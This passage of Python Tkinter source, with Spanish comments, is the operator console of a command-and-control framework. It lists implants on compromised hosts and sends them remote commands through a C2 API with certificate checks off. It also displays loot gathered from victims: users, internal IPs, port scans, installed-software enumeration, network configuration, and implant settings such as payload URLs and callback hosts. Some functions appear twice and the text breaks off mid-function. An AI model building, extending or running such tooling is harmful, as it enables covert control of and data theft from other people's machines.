       self.send_btn.pack(side=tk.RIGHT)\n\n        # Bind Enter key\n        self.entry.bind('\u003cReturn\u003e', lambda e: self.send_command(client_id))\n\n        # Bind Up/Down arrow keys for command history\n        self.entry.bind('\u003cUp\u003e', self.navigate_history_up)\n        self.entry.bind('\u003cDown\u003e', self.navigate_history_down)\n\n        # Configurar tags para colores\n        self.output.tag_config(\"command\", foreground=COLORS['accent_blue'])\n        self.output.tag_config(\"response\", foreground=COLORS['text_success'])\n        self.output.tag_config(\"error\", foreground=COLORS['text_error'])\n        self.output.tag_config(\"warning\", foreground=COLORS['text_warning'])\n\n    def load_command_history(self):\n        \"\"\"Carga el historial de comandos desde el archivo .log del cliente\"\"\"\n        if not self.client_id:\n            return\n\n        log_file_path = os.path.join(LOG_DIR, f\"{self.client_id}.log\")\n        if not os.path.exists(log_file_path):\n            return\n\n        try:\n            with open(log_file_path, 'r', encoding='utf-8') as f:\n                reader = csv.reader(f)\n                next(reader, None)  # Saltar la cabecera\n                for row in reader:\n                    if len(row) \u003e 9:  # Asegurarse de que la columna 'command' existe (índice 9)\n                        command = row[9].strip()\n                        if command and command.lower() not in ['none', 'null', '']:\n                            # Evitar duplicados consecutivos\n                            if not self.command_history or self.command_history[-1] != command:\n                                self.command_history.append(command)\n        except Exception as e:\n            print(f\"Error loading command history for {self.client_id}: {e}\")\n\n    def send_command(self, client_id):\n        cmd = self.entry.get().strip()\n        if not cmd: \n            return\n\n        # Agregar el comando al historial si no es un duplicado del último\n        if not self.command_history or self.command_history[-1] != cmd:\n            self.command_history.append(cmd)\n        self.history_index = len(self.command_history)  # Resetear índice al final\n\n        try:\n            # Mostrar comando en la consola\n            self.add_text(f\"\u003e {cmd}\", \"command\")\n\n            # Enviar comando al servidor\n            if client_id != \"GLOBAL\":\n                requests.post(f\"{API_BASE}/issue_command\", \n                            data={\"client_id\": client_id, \"command\": cmd}, verify=False)\n\n            # Limpiar el campo de entrada\n            self.entry.delete(0, tk.END)\n\n        except Exception as e:\n            self.add_text(f\"[ERROR] {str(e)}\", \"error\")\n\n    def navigate_history_up(self, event):\n        \"\"\"Navegar hacia arriba en el historial de comandos\"\"\"\n        if not self.command_history:\n            return \"break\"  # Evitar que la tecla haga algo más\n\n        if self.history_index \u003c= 0:\n            self.history_index = 0\n            return \"break\"\n\n        self.history_index -= 1\n        self.entry.delete(0, tk.END)\n        self.entry.insert(0, self.command_history[self.history_index])\n        return \"break\"  # Prevenir el comportamiento por defecto de la tecla\n\n    def navigate_history_down(self, event):\n        \"\"\"Navegar hacia abajo en el historial de comandos\"\"\"\n        if not self.command_history:\n            return \"break\"\n\n        if self.history_index \u003e= len(self.command_history) - 1:\n            self.history_index = len(self.command_history)\n            self.entry.delete(0, tk.END)  # Limpiar para escribir un nuevo comando\n            return \"break\"\n\n        self.history_index += 1\n        self.entry.delete(0, tk.END)\n        self.entry.insert(0, self.command_history[self.history_index])\n        return \"break\"\n\n    def add_text(self, text, tag=None):\n        self.output.insert(tk.END, f\"{text}\\n\", tag)\n        self.output.see(tk.END)\n\nclass ImplantCard(ttk.Frame):\n    def __init__(self, parent, client_id, on_select=None):\n        super().__init__(parent, style=\"Card.TFrame\")\n        self.client_id = client_id\n        self.on_select = on_select\n        self.latest_info = {}  # Almacenar la última info conocida\n        self.card_content = ttk.Frame(self, style=\"Modern.TFrame\")\n        self.card_content.pack(fill=tk.BOTH, expand=True, padx=10, pady=10)\n\n        # Cargar la última información del log\n        self.load_latest_client_info()\n\n        # Main content\n        content_frame = ttk.Frame(self, style=\"Modern.TFrame\")\n        content_frame.pack(fill=tk.BOTH, expand=True, padx=10, pady=10)\n        \n        # --- Header con icono y nombre ---\n        header_frame = ttk.Frame(content_frame, style=\"Modern.TFrame\")\n        header_frame.pack(fill=tk.X, pady=(0, 5))\n        \n        os_image = self.load_os_image(client_id)\n        if os_image:\n            icon_label = ttk.Label(header_frame, image=os_image)\n            icon_label.image = os_image\n        else:\n            os_icon = \"🖥️\" if \"windows\" in client_id.lower() else \"🐧\" if \"linux\" in client_id.lower() else \"🍎\"\n            icon_label = ttk.Label(header_frame, text=os_icon, font=('Segoe UI', 16))\n        icon_label.pack(side=tk.LEFT, padx=(0, 10))\n        \n        name_label = ttk.Label(header_frame, text=client_id, \n                              style=\"Title.TLabel\", font=('Segoe UI', 10, 'bold'))\n        name_label.pack(side=tk.LEFT, fill=tk.X, expand=True)\n\n        # Status indicator\n        self.status_canvas = tk.Canvas(header_frame, width=12, height=12, \n                                      bg=COLORS['bg_secondary'], highlightthickness=0)\n        self.status_canvas.pack(side=tk.RIGHT)\n        self.update_status_indicator()\n\n        # --- Información Detallada (NUEVO) ---\n        info_frame = ttk.Frame(content_frame, style=\"Modern.TFrame\")\n        info_frame.pack(fill=tk.X, pady=(5, 10))\n\n        # Hostname\n        hostname = self.latest_info.get('hostname', 'N/A')\n        ttk.Label(info_frame, text=f\"💻 Host: {hostname}\", \n                 style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(anchor=tk.W)\n\n        # IP y Usuario en la misma línea\n        ip_user_frame = ttk.Frame(info_frame, style=\"Modern.TFrame\")\n        ip_user_frame.pack(fill=tk.X)\n        ip = self.latest_info.get('ips', 'N/A')\n        user = self.latest_info.get('user', 'N/A')\n        ttk.Label(ip_user_frame, text=f\"🌐 IP: {ip}\", \n                 style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(side=tk.LEFT)\n        ttk.Label(ip_user_frame, text=f\"👤 User: {user}\", \n                 style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(side=tk.LEFT, padx=(10, 0))\n\n        # PID y Directorio de Trabajo\n        pid = self.latest_info.get('pid', 'N/A')\n        pwd = self.latest_info.get('result_pwd', 'N/A')\n        ttk.Label(info_frame, text=f\"🆔 PID: {pid}\", \n                 style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(anchor=tk.W)\n        ttk.Label(info_frame, text=f\"📁 PWD: {pwd}\", \n                 style=\"Status.TLabel\", foreground=COLORS['accent_green']).pack(anchor=tk.W)\n\n        # --- Última Actividad ---\n        last_activity = self.latest_info.get('last_activity', 'Desconocido')\n        ttk.Label(info_frame, text=f\"⏱️ Última actividad: {last_activity}\", \n                 style=\"Status.TLabel\", foreground=COLORS['text_warning']).pack(anchor=tk.W)\n        # --- Información del Implant (desde JSON) ---\n        implant_id = self.latest_info.get('implant_id', 'N/A')\n        created = self.latest_info.get('created', 'N/A')\n        ttk.Label(info_frame, text=f\"🆔 ID Implant: {implant_id}\", \n                style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(anchor=tk.W)\n        ttk.Label(info_frame, text=f\"📅 Creado: {created}\", \n         style=\"Status.TLabel\", foreground=COLORS['text_secondary']).pack(anchor=tk.W)\n        # --- Botones de acción ---\n        button_frame = ttk.Frame(content_frame, style=\"Modern.TFrame\")\n        button_frame.pack(fill=tk.X)\n        ttk.Button(button_frame, text=\"Consola\", style=\"Primary.TButton\",\n                  command=self.open_console).pack(side=tk.LEFT, padx=(0, 5))\n        ttk.Button(button_frame, text=\"Archivos\", style=\"Modern.TButton\",\n                  command=self.open_files).pack(side=tk.LEFT, padx=(0, 5))\n        ttk.Button(button_frame, text=\"Procesos\", style=\"Modern.TButton\",\n                  command=self.open_processes).pack(side=tk.LEFT)\n        self.view_mode = \"card\"  # inicialmente en modo tarjeta\n        self.toggle_btn = ttk.Button(button_frame, text=\"📋 Tabla\",\n                                    style=\"Modern.TButton\",\n                                    command=self.toggle_view)\n        print(f\"[DEBUG] Toggle view: {self.view_mode} -\u003e {'table' if self.view_mode == 'card' else 'card'}\")\n        self.toggle_btn.pack(side=tk.RIGHT)\n        # Click en toda la card\n        self.bind(\"\u003cButton-1\u003e\", self.on_card_click)\n        content_frame.bind(\"\u003cButton-1\u003e\", self.on_card_click)\n        for child in content_frame.winfo_children():\n            child.bind(\"\u003cButton-1\u003e\", self.on_card_click)\n\n    def load_latest_client_info(self):\n        \"\"\"Carga la información más reciente del cliente desde su archivo .log Y su archivo .json de configuración.\"\"\"\n        self.latest_info = {}  # Reiniciar\n\n        # --- Primero, cargar info del .log (como antes) ---\n        log_file_path = os.path.join(LOG_DIR, f\"{self.client_id}.log\")\n        if os.path.exists(log_file_path):\n            try:\n                with open(log_file_path, 'r', encoding='utf-8') as f:\n                    lines = f.readlines()\n                    if len(lines) \u003e= 2:\n                        last_line = lines[-1].strip()\n                        if last_line:\n                            reader = csv.reader([last_line])\n                            row = next(reader)\n                            if len(row) \u003e= 9:\n                                self.latest_info.update({\n                                    'os': row[1] if len(row) \u003e 1 else 'N/A',\n                                    'pid': row[2] if len(row) \u003e 2 else 'N/A',\n                                    'hostname': row[3] if len(row) \u003e 3 else 'N/A',\n                                    'ips': row[4] if len(row) \u003e 4 else 'N/A',\n                                    'user': row[5] if len(row) \u003e 5 else 'N/A',\n                                    'discovered_ips': row[6] if len(row) \u003e 6 else '',\n                                    'result_portscan': row[7] if len(row) \u003e 7 else '',\n                                    'result_pwd': row[8] if len(row) \u003e 8 else 'N/A',\n                                    'last_activity': datetime.fromtimestamp(os.path.getmtime(log_file_path)).strftime('%H:%M:%S')\n                                })\n            except Exception as e:\n                print(f\"Error loading latest info from .log for {self.client_id}: {e}\")\n\n        # --- SEGUNDO, cargar info del archivo JSON de configuración ---\n        config_file_path = os.path.join(LOG_DIR, f\"implant_config_{self.client_id}.json\")\n        if os.path.exists(config_file_path):\n            try:\n                with open(config_file_path, 'r', encoding='utf-8') as f:\n                    config_data = json.load(f)\n                    # Combinar con la info del log, priorizando el JSON si hay conflicto\n                    self.latest_info.update({\n                        'implant_id': config_data.get('id', 'N/A'),\n                        'binary_path': config_data.get('binary', 'N/A'),\n                        'url_binary': config_data.get('url_binary', 'N/A'),\n                        'rhost': config_data.get('rhost', 'N/A'),\n                        'user_agent': config_data.get('user_agent', 'N/A'),\n                        'created': config_data.get('created', 'N/A'),\n                        'sleep': config_data.get('sleep', 'N/A'),\n                        'maleable_route': config_data.get('maleable_route', 'N/A')\n                    })\n            except Exception as e:\n                print(f\"Error loading config from JSON for {self.client_id}: {e}\")\n\n    def update_status_indicator(self):\n        \"\"\"Actualiza el indicador de estado basado en la última actividad\"\"\"\n        # Lógica simple: si el archivo se modificó en los últimos 60 segundos, está activo\n        log_file_path = os.path.join(LOG_DIR, f\"{self.client_id}.log\")\n        if os.path.exists(log_file_path):\n            last_modified = os.path.getmtime(log_file_path)\n            is_active = (time.time() - last_modified) \u003c 60\n            color = COLORS['accent_green'] if is_active else COLORS['accent_yellow']\n        else:\n            color = COLORS['accent_red']\n\n        self.status_canvas.delete(\"all\")\n        self.status_canvas.create_oval(2, 2, 10, 10, fill=color, outline=color)\n\n    \n    def on_card_click(self, event):\n        if self.on_select:\n            self.on_select(self.client_id)\n    \n    def open_console(self):\n        if self.on_select:\n            self.on_select(self.client_id)\n    \n    def open_files(self):\n        # Implementar explorador de archivos\n        pass\n    \n    def open_processes(self):\n        # Implementar lista de procesos\n        pass\n\n    def load_os_image(self, client_id):  # IMPORTANTE: debe tener 'self' como método de clase\n        \"\"\"Cargar imagen del sistema operativo basado en el client_id\"\"\"\n        try:\n            # Determinar el tipo de OS\n            if \"windows\" in client_id.lower() or \"win\" in client_id.lower():\n                image_path = \"windows.png\"\n            elif \"linux\" in client_id.lower():\n                image_path = \"linux.png\"\n            elif \"mac\" in client_id.lower() or \"darwin\" in client_id.lower():\n                image_path = \"mac.png\"\n            else:\n                image_path = \"client.png\"\n            \n            # Debug: verificar la ruta\n            print(f\"Intentando cargar: {image_path}\")\n            print(f\"Archivo existe: {os.path.exists(image_path)}\")\n            \n            # Verificar si el archivo existe\n            if os.path.exists(image_path):\n                # Cargar y redimensionar imagen\n                img = Image.open(image_path)\n                img = img.resize((32, 32), Image.Resampling.LANCZOS)\n                print(f\"Imagen cargada exitosamente: {image_path}\")\n                return ImageTk.PhotoImage(img)\n            else:\n                print(f\"Archivo no encontrado: {image_path}\")\n                return None\n        except Exception as e:\n            print(f\"Error cargando imagen: {e}\")\n            return None\n\n    def toggle_view(self):\n        if self.view_mode == \"card\":\n            self.show_table_view()\n            self.view_mode = \"table\"\n            self.toggle_btn.config(text=\"🖼️ Tarjeta\")\n        else:\n            self.show_card_view()\n            self.view_mode = \"card\"\n            self.toggle_btn.config(text=\"📋 Tabla\")\n\n    def show_table_view(self):\n        # 1. Ocultar tarjeta\n        self.card_content.pack_forget()\n\n        # 2. Crear tabla solo una vez\n        if not hasattr(self, 'table_frame'):\n            self.table_frame = ttk.Frame(self, style=\"Card.TFrame\")\n            self.tree = ttk.Treeview(\n                self.table_frame,\n                columns=(\"Host\", \"IP\", \"User\", \"Url\", \"Rhost\", \"Created\"),\n                show=\"headings\",\n                height=1\n            )\n            self.tree.heading(\"Host\", text=\"Host\")\n            self.tree.heading(\"IP\", text=\"IP\")\n            self.tree.heading(\"User\", text=\"User\")\n            self.tree.heading(\"Url\", text=\"Url\")\n            self.tree.heading(\"Rhost\", text=\"Rhost\")\n            self.tree.heading(\"Created\", text=\"Created\")\n            # Colores visibles\n            style = ttk.Style()\n            style.configure(\"Table.Treeview\",\n                            background=COLORS['bg_secondary'],\n                            foreground=COLORS['text_primary'],\n                            fieldbackground=COLORS['bg_secondary'])\n            self.tree.config(style=\"Table.Treeview\")\n\n            self.tree.pack(fill=tk.X, padx=10, pady=10)\n\n        # 3. Limpiar e insertar fila\n        for item in self.tree.get_children():\n            self.tree.delete(item)\n        self.tree.insert(\"\", tk.END, values=(\n            self.latest_info.get('hostname', 'N/A'),\n            self.latest_info.get('ips', 'N/A'),\n            self.latest_info.get('user', 'N/A'),\n            self.latest_info.get('url_binary', 'N/A'),\n            self.latest_info.get('rhost', 'N/A'),\n            self.latest_info.get('created', 'N/A')\n        ))\n\n        # 4. ¡Mostrar frame!\n        self.table_frame.pack(fill=tk.X)\n        self.table_frame.update()  # \u003c- fuerza renderizado\n\n    def show_card_view(self):\n        if hasattr(self, 'table_frame'):\n            self.table_frame.pack_forget()\n        self.card_content.pack(fill=tk.BOTH, expand=True)\n\n# === FUNCIONES DE API MEJORADAS ===\ndef login():\n    global connection_status, status_bar\n    try:\n        resp = requests.post(f\"{API_BASE}/login\", \n                           data={\"username\": USERNAME, \"password\": PASSWORD}, \n                           verify=False, timeout=5)\n        if resp.status_code == 200:\n            connection_status = True\n            status_bar.update_status(\"Conectado al C2\", True)\n            show_notification(\"✓ Conectado al C2 exitosamente\", \"success\")\n            refresh_clients()\n            start_polling()\n        else:\n            connection_status = False\n            status_bar.update_status(\"Login fallido\", False)\n            show_notification(\"✗ Error en login\", \"error\")\n    except Exception as e:\n        connection_status = False\n        status_bar.update_status(f\"Error de conexión: {str(e)}\", False)\n        show_notification(f\"✗ No se pudo conectar: {str(e)}\", \"error\")\n\ndef show_notification(message, type=\"info\"):\n    \"\"\"Mostrar notificación en el sistema\"\"\"\n    colors = {\n        \"success\": COLORS['text_success'],\n        \"error\": COLORS['text_error'],\n        \"warning\": COLORS['text_warning'],\n        \"info\": COLORS['text_primary']\n    }\n    \n    if events_text:\n        timestamp = datetime.now().strftime(\"%H:%M:%S\")\n        events_text.insert(tk.END, f\"[{timestamp}] {message}\\n\")\n        events_text.tag_add(type, f\"end-2c linestart\", \"end-1c\")\n        events_text.tag_config(type, foreground=colors.get(type, COLORS['text_primary']))\n        events_text.see(tk.END)\n\ndef refresh_clients():\n    # Limpiar solo el contenido\n    for widget in implants_frame.winfo_children():\n        widget.destroy()\n\n    try:\n        resp = requests.get(f\"{API_BASE}/get_connected_clients\", verify=False, timeout=5)\n        data = resp.json()\n        clients = data.get(\"connected_clients\", [])\n\n        for client in clients:\n            card = ImplantCard(implants_frame, client, select_client)\n            card.pack(fill=tk.X, padx=5, pady=5)\n\n        show_notification(f\"✓ {len(clients)} implantes activos\", \"success\")\n\n    except Exception as e:\n        show_notification(f\"✗ Error actualizando clientes: {str(e)}\", \"error\")\n\ndef select_client(client_id):\n    global current_beacon\n    current_beacon = client_id\n    \n    # Crear o seleccionar pestaña del beacon\n    if client_id not in beacon_tabs:\n        create_beacon_tab(client_id)\n    \n    console_notebook.select(beacon_tabs[client_id])\n    show_notification(f\"→ Beacon seleccionado: {client_id}\", \"info\")\n\ndef create_beacon_tab(client_id):\n    \"\"\"Crea una nueva pestaña para un beacon, con subpestañas de Consola e Intel.\"\"\"\n    frame = ttk.Frame(console_notebook, style=\"Modern.TFrame\")\n    console_notebook.add(frame, text=f\"🔗 {client_id}\")\n\n    # Crear un notebook interno para este beacon específico\n    beacon_inner_notebook = ttk.Notebook(frame, style=\"Modern.TNotebook\")\n    beacon_inner_notebook.pack(fill=tk.BOTH, expand=True)\n\n    # Pestaña 1: Consola\n    console_frame = ttk.Frame(beacon_inner_notebook, style=\"Modern.TFrame\")\n    console = ModernConsole(console_frame, client_id)\n    console.pack(fill=tk.BOTH, expand=True)\n    beacon_inner_notebook.add(console_frame, text=\"💬 Consola\")\n\n    # Pestaña 2: Intel (¡NUEVO!)\n    intel_frame = ttk.Frame(beacon_inner_notebook, style=\"Modern.TFrame\")\n    create_intel_tab(intel_frame, client_id)\n    beacon_inner_notebook.add(intel_frame, text=\"🔍 Intel\")\n\n    # Guardar referencias\n    beacon_tabs[client_id] = frame\n    frame.console = console  # Mantener referencia a la consola\n    frame.intel_frame = intel_frame  # Referencia a la pestaña de intel (opcional)\n\n    return frame\n\ndef load_implant_config(client_id):\n    \"\"\"Carga la configuración del implant desde el archivo JSON.\"\"\"\n    config_file_path = os.path.join(LOG_DIR, f\"implant_config_{client_id}.json\")\n    if not os.path.exists(config_file_path):\n        return None\n\n    try:\n        with open(config_file_path, 'r', encoding='utf-8') as f:\n            return json.load(f)\n    except Exception as e:\n        print(f\"Error loading implant config for {client_id}: {e}\")\n        return None\n        \ndef create_intel_tab(parent, client_id):\n    \"\"\"Crea la pestaña de Inteligencia/Recon para un beacon específico.\"\"\"\n    # Frame principal con scroll\n    canvas = tk.Canvas(parent, bg=COLORS['bg_primary'], highlightthickness=0)\n    scrollbar = ttk.Scrollbar(parent, orient=\"vertical\", command=canvas.yview)\n    scrollable_frame = ttk.Frame(canvas, style=\"Modern.TFrame\")\n\n    scrollable_frame.bind(\n        \"\u003cConfigure\u003e\",\n        lambda e: canvas.configure(scrollregion=canvas.bbox(\"all\"))\n    )\n\n    canvas.create_window((0, 0), window=scrollable_frame, anchor=\"nw\")\n    canvas.configure(yscrollcommand=scrollbar.set)\n\n    canvas.pack(side=\"left\", fill=\"both\", expand=True)\n    scrollbar.pack(side=\"right\", fill=\"y\")\n\n    # Cargar datos del log\n    intel_data = load_intel_data(client_id)\n\n    # Sección: Hosts Descubiertos\n    if intel_data.get('discovered_ips'):\n        create_section_header(scrollable_frame, \"🌐 Hosts Descubiertos\")\n        for ip in intel_data['discovered_ips']:\n            ttk.Label(scrollable_frame, text=f\"• {ip}\", style=\"Modern.TLabel\").pack(anchor=tk.W, padx=20, pady=2)\n\n    # Sección: Escaneo de Puertos\n    if intel_data.get('portscan_results'):\n        create_section_header(scrollable_frame, \"🚪 Puertos Abiertos\")\n        for host, ports in intel_data['portscan_results'].items():\n            ttk.Label(scrollable_frame, text=f\"{host}:\", style=\"Title.TLabel\", font=('Segoe UI', 10, 'bold')).pack(anchor=tk.W, padx=20, pady=(5, 0))\n            for port, status in ports.items():\n                color = COLORS['text_success'] if status == 'open' else COLORS['text_error']\n                ttk.Label(scrollable_frame, text=f\"  • {port}: {status}\", foreground=color, style=\"Modern.TLabel\").pack(anchor=tk.W, padx=40)\n\n    # Sección: Software Útil\n    if intel_data.get('useful_software'):\n        create_section_header(scrollable_frame, \"🛠️ Software Detectado\")\n        for sw in intel_data['useful_software']:\n            ttk.Label(scrollable_frame, text=f\"• {sw}\", style=\"Modern.TLabel\").pack(anchor=tk.W, padx=20, pady=2)\n\n    # Sección: Configuración de Red\n    if intel_data.get('netconfig'):\n        create_section_header(scrollable_frame, \"📡 Configuración de Red\")\n        net_text = scrolledtext.ScrolledText(scrollable_frame, bg=COLORS['bg_secondary'], fg=COLORS['text_primary'], font=('Consolas', 9), height=10, wrap=tk.NONE)\n        net_text.insert(tk.END, intel_data['netconfig'])\n        net_text.config(state=tk.DISABLED)\n        net_text.pack(fill=tk.BOTH, expand=True, padx=20, pady=5)\n    # Sección: Configuración del Implant (desde JSON)\n    config_data = load_implant_config(client_id)  # \u003c-- NUEVA FUNCIÓN QUE DEFINIREMOS\n    if config_data:\n        create_section_header(scrollable_frame, \"⚙️ Configuración del Implant\")\n        details_frame = ttk.Frame(scrollable_frame, style=\"Modern.TFrame\")\n        details_frame.pack(fill=tk.X, padx=20, pady=5)\n\n        # Crear una grilla de 2 columnas para los pares clave-valor\n        row = 0\n        col = 0\n        max_cols = 2  # Número de columnas\n        for key, value in config_data.items():\n            if key in ['binary', 'url_binary', 'user_agent', 'payload']:  # Campos largos\n                ttk.Label(details_frame, text=f\"{key}:\", style=\"Modern.TLabel\", font=('Segoe UI', 9, 'bold')).grid(row=row, column=col, sticky=tk.W, padx=(0, 5), pady=2)\n                col += 1\n                text_widget = tk.Text(details_frame, height=2, width=40, bg=COLORS['bg_secondary'], fg=COLORS['text_primary'], font=('Consolas', 9), wrap=tk.WORD)\n                text_widget.insert(tk.END, str(value))\n                text_widget.config(state=tk.DISABLED, relief='flat', borderwidth=0)\n                text_widget.grid(row=row, column=col, sticky=tk.EW, padx=(0, 10), pady=2)\n                row += 1\n                col = 0\n            else:\n                ttk.Label(details_frame, text=f\"{key}:\", style=\"Modern.TLabel\", font=('Segoe UI', 9, 'bold')).grid(row=row, column=col, sticky=tk.W, padx=(0, 5), pady=2)\n                ttk.Label(details_frame, text=str(value), style=\"Modern.TLabel\").grid(row=row, column=col+1, sticky=tk.W, padx=(0, 10), pady=2)\n                col += 2\n                if col \u003e= max_cols * 2:\n                    col = 0\n                    row += 1\n\n        # Hacer que las columnares se expandan\n        for i in range(max_cols * 2):\n            details_frame.columnconfigure(i, weight=1 if i % 2 == 1 else 0)\ndef create_section_header(parent, title):\n    \"\"\"Crea un encabezado de sección para la pestaña de Intel.\"\"\"\n    frame = ttk.Frame(parent, style=\"Modern.TFrame\")\n    frame.pack(fill=tk.X, pady=(15, 5))\n    ttk.Label(frame, text=title, style=\"Title.TLabel\", font=('Segoe UI', 11, 'bold')).pack(side=tk.LEFT)\n    ttk.Separator(frame, orient='horizontal').pack(side=tk.LEFT, fill=tk.X, expand=True, padx=(10, 0))\n\ndef load_intel_data(client_id):\n    \"\"\"Extrae y parsea datos de inteligencia del archivo .log del cliente.\"\"\"\n    data = {\n        'discovered_ips': set(),\n        'portscan_results': {},\n        'useful_software': set(),\n        'netconfig': ''\n    }\n\n    log_file_path = os.path.join(LOG_DIR, f\"{client_id}.log\")\n    if not os.path.exists(log_file_path):\n        return data\n\n    try:\n        with open(log_file_path, 'r', encoding='utf-8') as f:\n            reader = csv.reader(f)\n            next(reader, None)  # Saltar cabecera\n\n            for row in reader:\n                if len(row) \u003c 11:\n                    continue\n\n                command = row[9].strip().lower()\n                output = row[10].strip()\n\n                # Parsear discovered_ips (del campo row[6])\n                if len(row) \u003e 6 and row[6]:\n                    ips = [ip.strip() for ip in row[6].split(',')]\n                    data['discovered_ips'].update(ips)\n\n                # Parsear result_portscan (del campo row[7])\n                if len(row) \u003e 7 and row[7]:\n                    # Suponiendo formato \"port:status\" o \"ip:port:status\"\n                    entries = row[7].split(',')\n                    for entry in entries:\n                        if ':' in entry:\n                            parts = entry.split(':')\n                            if len(parts) \u003e= 2:\n                                # Asignar al host actual (row[4]) o a 'localhost'\n                                host = row[4] if len(row) \u003e 4 and row[4] else 'localhost'\n                                port = parts[0]\n                                status = parts[1] if len(parts) \u003e 1 else 'unknown'\n                                if host not in data['portscan_results']:\n                                    data['portscan_results'][host] = {}\n                                data['portscan_results'][host][port] = status\n\n                # Detectar software útil desde el comando 'softenum'\n                if command == 'softenum:' and 'Useful software:' in output:\n                    software_list = output.split('Useful software: ')[-1]\n                    sw_items = [sw.strip() for sw in software_list.split(',')]\n                    data['useful_software'].update(sw_items)\n\n                # Guardar la última configuración de red\n                if command == 'netconfig:':\n                    data['netconfig'] = output\n\n    except Exception as e:\n        print(f\"Error loading intel data for {client_id}: {e}\")\n\n    # Convertir sets a listas ordenadas para la UI\n    data['discovered_ips'] = sorted(list(data['discovered_ips']))\n    data['useful_software'] = sorted(list(data['useful_software']))\n\n    return data\n\ndef is_client_active(client_id):\n    log_path = os.path.join(LOG_DIR, f\"{client_id}.log\")\n    if not os.path.exists(log_path):\n        return False\n    return (time.time() - os.path.getmtime(log_path)) \u003c 60\n\ndef load_latest_client_info_dict(client_id):\n    info = {}\n    log_path = os.path.join(LOG_DIR, f\"{client_id}.log\")\n    json_path = os.path.join(LOG_DIR, f\"implant_config_{client_id}.json\")\n\n    if os.path.exists(log_path):\n        try:\n            with open(log_path, 'r', encoding='utf-8') as f:\n                last_line = f.readlines()[-1].strip()\n                reader = csv.reader([last_line])\n                row = next(reader)\n                if len(row) \u003e= 9:\n                    info.update({\n                        'hostname': row[3],\n                        'ips': row[4],\n                        'user': row[5],\n                        'pid': row[2],\n                        'result_pwd': row[8],\n                    })\n        except:\n            pass\n\n    if os.path.exists(json_path):\n        try:\n            with open(json_path, 'r', encoding='utf-8') as f:\n                data = json.load(f)\n                info.update({\n                    'url_binary': data.get('url_binary', 'N/A'),\n                    'created': data.get('created', 'N/A'),\n                })\n        except:\n            pass\n\n    return info\n\ndef refresh_table_view(tree):\n    for item in tree.get_children():\n        tree.delete(item)\n\n    try:\n        resp = requests.get(f\"{API_BASE}/get_connected_clients\", verify=False, timeout=5)\n        data = resp.json()\n        clients = data.get(\"connected_clients\", [])\n\n        for client_id in clients:\n            info = load_latest_client_info_dict(client_id)\n            status = \"🟢 Activo\" if is_client_active(client_id) else \"🟡 Inactivo\"\n            tree.insert(\"\", tk.END, values=(\n                info.get('hostname', 'N/A'),\n                info.get('ips', 'N/A'),\n                info.get('user', 'N/A'),\n                info.get('pid', 'N/A'),\n                info.get('url_binary', 'N/A'),\n                info.get('created', 'N/A'),\n                status\n            ))\n    except Exception as e:\n        show_notification(f\"Error actualizando tabla: {str(e)}\", \"error\")\n\ndef create_table_view_frame(parent):\n    # Crear frame fresco CADA vez\n    frame = ttk.Frame(parent, style=\"Card.TFrame\")\n    frame.pack(fill=tk.BOTH, expand=True, padx=10, pady=10)\n\n    columns = (\"Hostname\", \"IP\", \"User\", \"PID\", \"URL\", \"Created\", \"Status\")\n    tree = ttk.Treeview(frame, columns=columns, show=\"headings\", selectmode=\"browse\")\n\n    for col in columns:\n        tree.heading(col, text=col)\n        tree.column(col, width=120, anchor=tk.W)\n\n    style = ttk.Style()\n    style.configure(\"Table.Treeview\",\n                    background=COLORS['bg_secondary'],\n                    foreground=COLORS['text_primary'],\n                    fieldbackground=COLORS['bg_secondary'],\n                    rowheight=25)\n\n    tree.config(style=\"Table.Treeview\")\n    tree.pack(fill=tk.BOTH, expand=True)\n\n    refresh_table_view(tree)\n\n    def on_table_select(event):\n        selected = tree.selection()\n        if selected:\n            item = tree.item(selected[0])\n            client_id = item['values'][0]  # hostname = client_id\n            select_client(client_id)\n\n    tree.bind(\"\u003c\u003cTreeviewSelect\u003e\u003e\", on_table_select)\n\n\ndef toggle_global_view():\n    global global_view_mode\n\n    # Limpiar TODO el contenido de implants_frame (sin destruir el frame)\n    for widget in implants_frame.winfo_children():\n        widget.destroy()\n\n    if global_view_mode == \"card\":\n        # → Cambiar a vista tabla\n        create_table_view_frame(implants_frame)  # Crear tabla fresca\n        if toggle_view_btn and toggle_view_btn.winfo_exists():\n            toggle_view_btn.config(text=\"🖼️ Vista Tarjetas\")\n        global_view_mode = \"table\"\n\n    else:\n        # → Cambiar a vista tarjetas\n        refresh_clients()  # Recrea las tarjetas\n        if toggle_view_btn and toggle_view_btn.winfo_exists():\n            toggle_view_btn.config(text=\"📋 Vista Tabla\")\n        global_view_mode = \"card\"\n\ndef create_section_header(parent, title):\n    \"\"\"Crea un encabezado de sección para la pestaña de Intel.\"\"\"\n    frame = ttk.Frame(parent, style=\"Modern.TFrame\")\n    frame.pack(fill=tk.X, pady=(15, 5))\n    ttk.Label(frame, text=title, style=\"Title.TLabel\", font=('Segoe UI', 11, 'bold')).pack(side=tk.LEFT)\n    ttk.Separator(frame, orient='horizontal').pack(side=tk.LEFT, fill=tk.X, expand=True, padx=(10, 0))\n\ndef load_intel_data(client_id):\n    \"\"\"Extrae y parsea datos de inteligencia del archivo .log del cliente.\"\"\"\n    data = {\n        'discovered_ips': set(),\n        'portscan_results': {},\n        'useful_software': set(),\n        'netconfig': ''\n    }\n\n    log_file_path = os.path.join(LOG_DIR, f\"{client_id}.log\")\n    if not os.path.exists(log_file_path):\n        return data\n\n    try:\n        with open(log_file_path, 'r', encoding='utf-8') as f:\n            reader = csv.reader(f)\n            next(reader, None)  # Saltar cabecera\n\n            for row in reader:\n                if len(row) \u003c 11:\n                    continue\n\n                command = row[9].strip().lower()\n                output = row[10].strip()\n\n                # Parsear discovered_ips (del campo row[6])\n                if len(row) \u003e 6 and row[6]:\n                    ips = [ip.strip() for ip in row[6].split(',')]\n                    data['discovered_ips'].update(ips)\n\n                # Parsear result_portscan (del campo row[7])\n                if len(row) \u003e 7 and row[7]:\n                    # Suponiendo formato \"ip:port:status\" o \"port:status\"\n                    entries = row[7].split(',')\n                    for entry in entries:\n                        if ':' in entry:\n                            parts = entry.split(':')\n                            if len(parts) \u003e= 2:\n                                port = parts[0]\n                                status = parts[1]\n                                # Asignar al host actual (row[4]) o a 'localhost'\n                                host = row[4] if len(row) \u003e 4 else 'localhost'\n                                if host not in 